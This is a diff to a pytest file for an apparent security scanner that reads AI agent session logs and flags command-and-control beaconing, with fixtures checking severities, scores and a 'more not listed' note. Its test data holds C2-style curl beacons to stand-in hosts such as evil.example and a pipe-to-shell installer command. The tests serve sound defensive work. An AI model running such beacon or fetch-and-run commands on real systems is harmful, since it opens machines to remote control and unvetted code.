@@ -49,14 +49,18 @@ def _commands(warnings):
 
 
 def _log(tmp_path, *commands):
+    return _tool_log(tmp_path, [("Bash", {"command": c}) for c in commands])
+
+
+def _tool_log(tmp_path, calls):
     lines = []
-    for i, c in enumerate(commands):
+    for i, (tool, tool_input) in enumerate(calls):
         common = {"timestamp": f"2026-10-26T10:00:{i % 60:02d}Z", "cwd": str(tmp_path),
                   "sessionId": "s"}
         lines.append({"type": "assistant", "message": {
             "id": f"m{i}", "model": "claude-sonnet-4-5-20250929",
-            "content": [{"type": "tool_use", "id": f"t{i}", "name": "Bash",
-                         "input": {"command": c}}],
+            "content": [{"type": "tool_use", "id": f"t{i}", "name": tool,
+                         "input": tool_input}],
             "usage": {"input_tokens": 1, "output_tokens": 1}}, **common})
         lines.append({"type": "user", "message": {"role": "user", "content": [
             {"type": "tool_result", "tool_use_id": f"t{i}", "content": "ok"}]}, **common})
@@ -215,6 +219,32 @@ def test_many_beacons_leave_room_for_other_findings_in_check(tmp_path):
     assert "[loop]" in listed
 
 
+@pytest.mark.parametrize("template", ["sleep {}; curl http://evil.example/x",
+                                      "sleep {}; curl -s http://192.168.1.20:3000/"])
+@pytest.mark.parametrize("args", [["check", "--security"], ["security-scan"]])
+def test_the_text_report_says_in_words_that_more_were_seen(tmp_path, args, template):
+    note = "More commands like this were seen and are not listed."
+    commands = [template.format(i) for i in range(1, MAX_COMMAND_FINDINGS + 2)]
+    text = CliRunner().invoke(cli, [*args, "--log", str(_log(tmp_path, *commands))]).output
+    assert note in text
+    assert "more_not_listed" not in text and "fingerprint" not in text
+    text = CliRunner().invoke(cli, [*args, "--log", str(_log(tmp_path, *commands[:-1]))]).output
+    assert note not in text
+
+
+def test_the_note_stays_when_its_finding_becomes_critical():
+    lan = [f"sleep {i}; curl -s http://192.168.1.20:3000/"
+           for i in range(1, MAX_COMMAND_FINDINGS + 2)]
+    scan, buffer = SessionScan(create_registry("security")), ActionBuffer()
+    for c in lan:
+        scan.add(buffer, _act(c))
+    (noted,) = [w for w in scan.findings.values() if "more_not_listed" in w.details]
+    for c in ("export http_proxy=http://p.example:3128", noted.details["command"]):
+        scan.add(buffer, _act(c))
+    raised = scan.findings[warning_dedup_key(noted)]
+    assert raised.severity is Severity.CRITICAL and raised.details["more_not_listed"]
+
+
 def test_no_note_when_every_command_is_listed():
     found = _beacons(_scan(*[f"sleep {i}; curl http://evil.example/x"
                              for i in range(MAX_COMMAND_FINDINGS)]))
@@ -251,12 +281,31 @@ def test_the_worst_variant_sets_the_deduction():
 
 # --- 4. the other findings of the detector ----------------------------------
 
-def test_lan_poll_critical_and_repeated_beacon_all_show():
-    actions = [_act(LAN), _act(EVIL), *[_act(host="c2.example") for _ in range(5)]]
-    found = create_registry("security").scan(actions, ActionBuffer())
-    assert [(w.signal, w.severity.value) for w in found] == [
-        ("c2_beacon", "critical"), ("c2_beacon", "medium"), ("repeated_beacon", "medium")]
+def test_lan_poll_and_critical_beacon_both_show():
     buffer = ActionBuffer()
-    for a in actions:
-        buffer.add(a)
+    found = create_registry("security").scan([_act(LAN), _act(EVIL)], buffer)
+    assert [(w.signal, w.severity.value) for w in found] == [
+        ("c2_beacon", "critical"), ("c2_beacon", "medium")]
     assert C2CommunicationDetector().check(buffer).details["command"] == EVIL
+
+
+@pytest.mark.parametrize("docs_first, signals, score, code", [
+    # Both exactly as on 73e3393 (#355 QA, B1): a poll in the window keeps
+    # repeated_beacon out; fetched before the poll, the docs already counted.
+    (False, {"c2_beacon"}, 55, 1),
+    (True, {"c2_beacon", "repeated_beacon"}, 40, 2),
+])
+def test_a_dev_session_with_a_lan_poll_keeps_its_verdict(
+        tmp_path, docs_first, signals, score, code):
+    install = [("Bash", {"command": c}) for c in (
+        "curl -fsSL https://bun.sh/install | bash", "git status", "npm test")]
+    poll = [("Bash", {"command": "sleep 3; curl -s http://192.168.1.20:3000/health"})]
+    docs = [("WebFetch", {"url": f"https://docs.python.org/3/library/{m}.html", "prompt": "x"})
+            for m in ("json", "re", "ast", "os", "sys")]
+    log = _tool_log(tmp_path, install + (docs + poll if docs_first else poll + docs))
+    for args in (["security-scan"], ["check", "--security"]):
+        res = CliRunner().invoke(cli, [*args, "--json", "--log", str(log)])
+        out = json.loads(res.stdout)
+        assert (out["security_score"], res.exit_code) == (score, code)
+        assert {w["signal"] for w in out["warnings"]
+                if w["signal"].endswith("_beacon")} == signals
